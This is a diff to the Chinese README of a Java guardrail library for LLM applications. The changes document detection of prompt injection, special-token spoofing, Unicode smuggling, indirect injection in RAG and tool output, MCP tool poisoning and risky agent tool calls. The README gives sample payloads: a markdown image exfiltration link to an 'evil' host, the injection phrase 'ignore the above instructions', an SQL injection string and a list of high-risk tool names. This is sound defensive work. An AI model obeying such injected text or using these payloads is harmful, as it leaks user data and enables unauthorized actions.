@@ -13,8 +13,13 @@
 
 | 能力 | 说明 |
 |---|---|
-| 提示词注入检测 | 指令覆盖 / 越狱角色 / 提示词窃取 / 数据套取，中英文规则库，打分制 warn/block 双阈值 |
-| 输出泄露检测 | AI 回复疑似泄露系统提示词/内部信息时告警或拦截；内置 8 条密钥格式规则（OpenAI/Stripe/AWS/GitHub/GitLab/Slack/PEM 私钥/JWT），高置信度前缀匹配、否定回顾控误报 |
+| 提示词注入检测 | 指令覆盖 / 越狱角色 / 提示词窃取 / 数据套取 / 特殊 token 伪造（`<\|im_start\|>`、`[INST]`、`<<SYS>>`、角色伪标签），中英文规则库，打分制 warn/block 双阈值 |
+| 变形绕过归一化 | 全角/NFKC、同形字（西里尔/希腊）还原、零宽字符清除；**解码 Unicode 标签字符（ASCII smuggling）**、清除双向覆盖控制符/变体选择符等隐形字符攻击载体；**对 Base64 / 十六进制 / URL 编码 / ROT13 / 单字符点分隔的注入载荷解码后补扫**（解码副本只用于检测，不改原文） |
+| 输出泄露检测 | AI 回复疑似泄露系统提示词/内部信息时告警或拦截；内置 13 条高置信度密钥格式规则（OpenAI/Anthropic、Stripe、AWS、GitHub、GitLab、Slack、PEM 私钥、JWT、Google、HuggingFace、npm、PyPI、SendGrid），前缀匹配 + 否定回顾控误报 |
+| 不当输出处理防护 | 识别输出中的 Markdown/HTML 图片外带通道（`![](https://evil/?d=...)`）、`<script>`/`<iframe>`/`srcdoc`、`javascript:`/`vbscript:`/`data:text/html` 伪协议、内联事件处理器（`onerror=` 等），防 XSS 与渲染型数据外泄（OWASP LLM05） |
+| 间接提示词注入检测 | `checkUntrustedContent` 扫描 RAG 检索片段 / 工具返回 / 网页抓取内容中夹带的指令注入，独立审计类型 `UNTRUSTED_INJECTION`，**不计入用户封禁**（被投毒的是文档而非用户） |
+| Agent 工具调用防护 | `checkToolCall` 在工具真正执行前校验：工具名黑白名单、高危工具名词元（exec/rm/delete/transfer…）、参数中的命令注入/路径穿越/SQL 注入/SSRF/NUL 字节/超长参数、参数内夹带注入（含编码载荷解码），并按来源滑动窗口限流防失控循环；**高危动作可要求人工二次确认，并限定单来源高危调用预算**；独立审计类型 `TOOL_CALL`（OWASP LLM06） |
+| MCP 工具清单防护 | `checkToolManifest` 扫描 MCP / 插件工具 **description 中的提示词注入**（Tool Poisoning），并对"工具名+描述"计算 SHA-256 **指纹钉住**，清单被偷偷修改（rug pull）即告警/拦截；独立审计类型 `TOOL_MANIFEST`，默认不处罚终端用户 |
 | 金融合规检测（输出侧） | 收益承诺、内幕消息、必涨荐股等监管红线表述；句级 SANITIZE / 整段 REPLACE / BLOCK 三种处置 |
 | 金融诱导检测（输入侧） | 用户索取违规金融内容（16 条内置规则）；独立阈值、独立审计、**不计入封禁** |
 | 多轮越狱检测 | 会话指纹 + 多轮拼接扫描 + 会话风险累积器，防"拆句绕过" |
@@ -22,7 +27,7 @@
 | 自动封禁 | 软硬双阈值（拦截/限流分轨计数）、TTL 自动解封、Redis 版跨实例共享 |
 | LLM 二次判断 | 可选 SPI：规则命中后调用另一个模型复核，显著降误报；带超时与 fail-open |
 | 豁免名单 | "用户 + 规则"维度精准放行，沉淀 dry-run 期误报，支持 TTL |
-| 审计 | AuditRecorder SPI；snippet 自动 PII 打码（身份证/手机号/卡号）后截断 |
+| 审计 | AuditRecorder SPI；snippet 自动 PII 打码（身份证/银行卡/手机号/邮箱）后截断 |
 | 指标 | GuardMetrics SPI；micrometer 实现输出 Prometheus 计数器 |
 | 告警 | AlertNotifier SPI；冷却去重防风暴；含 Redis fail-open 运维告警 |
 | 规则热加载 | YAML 规则文件监听，四段规则可停用内置、追加自定义 |
@@ -201,6 +206,51 @@ GuardVerdict v = guard.checkInput(text, "/my/path", userId, ip);
 3. 规则层误报（某条内置规则普遍误报）再用 `rules.disabled` 停用，或经 `judge.enabled` 让 LLM 复核兜底；
 4. 误报率收敛后关闭 dry-run，开启真实拦截与封禁。
 
+### 场景 7：RAG / 工具调用——间接提示词注入防护
+
+检索到的文档、插件/工具返回、网页抓取内容都可能被攻击者投毒，夹带"忽略以上指令…"这类注入。
+用 `checkUntrustedContent` 与用户直输分开检测（独立审计事件、**不计入用户封禁**）：
+
+```java
+// 把检索片段/工具输出作为上下文喂给模型前先过一遍
+GuardVerdict ctx = guard.checkUntrustedContent(retrievedChunk, "/rag/retrieve", userId, ip);
+if (ctx.isBlocked()) {
+  retrievedChunk = ""; // 丢弃或改用净化版本，不要把它拼进 prompt
+}
+```
+
+注入规则同时覆盖特殊 token 伪造（`<|im_start|>`、`[INST]`、`<<SYS>>`）与隐形字符载体
+（Unicode 标签字符走私、双向覆盖），归一化阶段即还原/清除，避免"肉眼看不见的指令"绕过。
+
+### 场景 8：Agent 工具/函数调用防护（OWASP LLM06 Excessive Agency）
+
+模型输出要调用工具（查库、发请求、执行代码、转账等）时，在**真正执行前**校验工具名与参数，
+防止提示词注入诱导模型调用高危工具、或在参数里夹带命令注入/越权操作：
+
+```java
+ToolCallVerdict tv = guard.checkToolCall("run_query",
+    Collections.singletonMap("sql", "' or 1=1 --"), "/api/ai/agent", userId, clientIp);
+if (!tv.allowed()) {
+  // 拒绝执行，并把原因回传给模型
+  return "工具调用被拒绝：" + tv.reason();
+}
+```
+
+可用白名单只放行既定工具（`tool-call.allowed-tools`），或对 `exec/delete/transfer` 类高危工具
+开启硬拦（`tool-call.block-high-risk=true`）。工具规则同样支持 `rules.disabled/custom/override`。
+
+高危动作（转账/删库/发信）建议列入 `confirm-tools`（或开启 `confirm-high-risk`），返回
+`REQUIRE_CONFIRM` 后走人工审批；再用 `max-high-risk-per-session` 限制单来源的高危调用预算。
+
+MCP 工具的 description 本身也是注入载体，加载工具清单时先过一遍，并钉住可信基线：
+
+```java
+// Map<工具名, 工具描述>
+GuardVerdict mv = guard.checkToolManifest(tools, "/mcp/load", userId, ip);
+if (mv.blocked()) { /* 拒绝加载该工具清单 */ }
+guard.pinToolManifest(tools); // 人工审批通过后钉住指纹；之后描述被篡改（rug pull）即告警/拦截
+```
+
 ## 配置参考
 
 前缀 `ai.guard.`，全部配置均有安全默认值。
@@ -221,6 +271,7 @@ GuardVerdict v = guard.checkInput(text, "/my/path", userId, ip);
 | `input.enabled` | `true` | 输入检测开关 |
 | `input.warn-threshold` / `block-threshold` | `20` / `40` | 打分阈值 |
 | `input.dry-run` | 继承全局 | 分段独立影子模式 |
+| `input.decode-obfuscation` | `true` | 对 Base64 / Hex / URL 编码 / ROT13 / 单字符分隔的注入载荷解码后补扫 |
 | `input.rules.disabled` | — | 停用内置规则 id 列表 |
 | `input.rules.custom` | — | 追加自定义规则（id/category/pattern/score/description） |
 | `output.*` | 同构 | 输出侧泄露检测 |
@@ -263,6 +314,36 @@ GuardVerdict v = guard.checkInput(text, "/my/path", userId, ip);
 |---|---|---|
 | `judge.enabled` | `false` | 规则命中后调用 `InjectionJudge` SPI 复核 |
 | `judge.timeout-seconds` | `5` | 判定超时，超时按 fail-open 处理 |
+
+### tool-call（Agent 工具调用防护，默认开启）
+
+| 键 | 默认 | 说明 |
+|---|---|---|
+| `tool-call.enabled` | `true` | 开关；仅当调用 `checkToolCall` 时生效，无额外开销 |
+| `tool-call.allowed-tools` | 空 | 允许名单（非空时仅允许这些工具，大小写不敏感） |
+| `tool-call.denied-tools` | 空 | 禁用名单（命中即拦，优先于白名单） |
+| `tool-call.block-high-risk` | `false` | 高危工具名词元（exec/rm/delete/transfer…）是否硬拦；false=仅 WARN |
+| `tool-call.warn-threshold` / `block-threshold` | `20` / `40` | 打分阈值 |
+| `tool-call.max-arg-length` | `4000` | 参数序列化长度上限，超出记 `tool-arg-too-large` |
+| `tool-call.scan-args-for-injection` | `true` | 用输入注入规则扫描参数内夹带的指令 |
+| `tool-call.count-toward-ban` | `true` | BLOCK 是否计入自动封禁 |
+| `tool-call.confirm-tools` | 空 | 需人工二次确认的工具名单（返回 `REQUIRE_CONFIRM`，不自动执行、不计封禁） |
+| `tool-call.confirm-high-risk` | `false` | 高危词元工具是否也升级为需人工确认 |
+| `tool-call.max-high-risk-per-session` | `0` | 单来源在窗口内允许的高危调用次数（按尝试计数，含待人工确认）；`0`=不限（会话能力预算） |
+| `tool-call.high-risk-window` | `1h` | 高危调用预算窗口 |
+| `tool-call.rate-limit-enabled` | `true` | 工具调用频次限制（按 ip+userId 分桶的滑动窗口） |
+| `tool-call.rate-limit-capacity` / `rate-limit-window` | `30` / `1m` | 窗口内允许的工具调用次数 |
+| `tool-call.rate-limit-max-keys` | `10000` | 限流内存中最多保留的来源 key 数（超限 LRU 驱逐） |
+
+### tool-manifest（MCP 工具清单防护，默认开启）
+
+| 键 | 默认 | 说明 |
+|---|---|---|
+| `tool-manifest.enabled` | `true` | 开关；仅在调用 `checkToolManifest` 时生效 |
+| `tool-manifest.warn-threshold` / `block-threshold` | `20` / `40` | 描述注入与指纹不匹配的打分阈值 |
+| `tool-manifest.pinned-fingerprint` | 空 | 人工确认过的工具清单指纹；空=只扫描述、不做篡改检测 |
+| `tool-manifest.max-description-length` | `2000` | 单个工具描述的最大扫描长度 |
+| `tool-manifest.count-toward-ban` | `false` | 清单投毒/篡改是否计入用户封禁（供应链问题默认不罚用户） |
 
 ### allowlist / audit / alert
 
@@ -311,6 +392,9 @@ GuardVerdict v = guard.checkInput(text, "/my/path", userId, ip);
 | `ai.guard.ratelimit.rejected` | — | 限流拒绝次数 |
 | `ai.guard.compliance` | `action` | 合规处置（SANITIZE/REPLACE/BLOCK…） |
 | `ai.guard.induction` | `action` | 诱导检测动作 |
+| `ai.guard.toolcall` | `action` | Agent 工具调用结论（PASS/WARN/DRY_RUN/BLOCK/REQUIRE_CONFIRM） |
+| `ai.guard.toolmanifest` | `action` | MCP 工具清单结论（PASS/WARN/DRY_RUN/BLOCK） |
+| `ai.guard.untrusted` | `action` | 不可信内容注入结论（WARN/DRY_RUN/BLOCK，独立于用户输入指标） |
 | `ai.guard.redis.failopen` | `op` | Redis 降级次数（**监控盲区补位**） |
 
 ### 审计
